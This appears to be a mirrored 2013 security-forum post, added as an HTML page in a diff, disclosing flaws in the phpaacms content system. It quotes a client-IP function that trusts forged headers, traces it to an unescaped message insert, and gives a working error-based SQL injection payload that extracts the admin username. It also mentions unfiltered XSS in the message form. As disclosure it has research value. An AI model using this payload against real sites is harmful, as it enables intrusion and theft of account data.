@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpaacms注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpaacms注入漏洞</h1>
+
+<div class="meta">
+
+作者：Desperado
+
+<br>
+
+发布时间：2013-11-15 06:31:41
+
+<br>
+
+浏览：6330
+
+&nbsp;&nbsp;
+
+评论：27
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpaacms注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-11-15 06:31:41</span>
+<span class="meta_comments"><a href="articles-24890.html#comments">27</a></span>
+                        <span class="meta_author"><a href="members-profile-6085.html" title="Desperado" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Desperado</a></span>
+                        <span class="meta_eyes">6330</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+本来应该是注册会员了，怎么又变回新手上路了，我这几个星期内起码已经发了两个主题了，可是还是被提醒要封号. What's the hell going on??<br>
+所以不能在脚本检测区发帖了，看某黑客发了个此cms的漏洞，就下个了读下。<br>
+<br>
+1.留言表处，无过滤，xss随意乱插.(这里就不演示了)<br>
+2.getip注入，这个老生常谈的问题了,$_SERVER无视gpc<br>
+<br>
+include/functions.php:<div id="code0"><pre><code class="php">/**<br>
+ * phpaa公共PHP函数库<br>
+ * @author phpaa<br>
+ */<br>
+<br>
+/**<br>
+ * 获取客户端IP<br>
+ * <br>
+ * @return string<br>
+ */<br>
+<br>
+function get_client_ip(){<br>
+&nbsp; &nbsp;if (getenv("HTTP_CLIENT_IP") &amp;&amp; strcasecmp(getenv("HTTP_CLIENT_IP"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("HTTP_CLIENT_IP");<br>
+&nbsp; &nbsp;else if (getenv("HTTP_X_FORWARDED_FOR") &amp;&amp; strcasecmp(getenv("HTTP_X_FORWARDED_FOR"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("HTTP_X_FORWARDED_FOR");<br>
+&nbsp; &nbsp;else if (getenv("REMOTE_ADDR") &amp;&amp; strcasecmp(getenv("REMOTE_ADDR"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("REMOTE_ADDR");<br>
+&nbsp; &nbsp;else if (isset($_SERVER['REMOTE_ADDR']) &amp;&amp; $_SERVER['REMOTE_ADDR'] &amp;&amp; strcasecmp($_SERVER['REMOTE_ADDR'], "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = $_SERVER['REMOTE_ADDR'];<br>
+&nbsp; &nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = "unknown";<br>
+&nbsp; &nbsp;return($ip); //我可以注你吗？ip.&nbsp;&nbsp;随意伪造个client_ip和x_forwarded_for都可以。<br>
+}</code></pre></div>追踪此函数到message.php:<div id="code1"><pre><code class="php">if(isset($_POST['name'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($_POST['name'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit ("&lt;script&gt;alert('称呼为空！'); window.history.go(-1);&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }elseif(empty($_POST['content'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit ("&lt;script&gt;alert('内容不能为空！');window.history.go(-1);&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $record = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'title'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['title'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'name'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['name'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //'sex'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['sex'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //'qq'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['qq'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //'phone'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['phone'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //'email'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['email'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //'address'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['address'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'content'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['content'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'ip'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;get_client_ip(),<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'created_date'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;date ( "Y-m-d H:i:s" )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $id = $db-&gt;save('phpaadb_message',$record);</code></pre></div>由于留言要管理员审核, 只能用报错注入了.<br>
+<br>
+exp:<br>
+11.1.1.1','11-11'),('','jj',(select * from phpaacms_message where id=3 and (select 1 from&nbsp;&nbsp;(select count(*),concat((select username from phpaacms_users where userid=1),floor(rand(0)*2))x from information_schema.tables group by x)a)),'1.1.1.1','2033-11-15 05:49:42')#<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/13111506312f4267fc025c7e03.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/13111506312f4267fc025c7e03.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6085.html"><span>Desperado</span></a><span class="posts">21篇文章</span><span class="posts">195篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
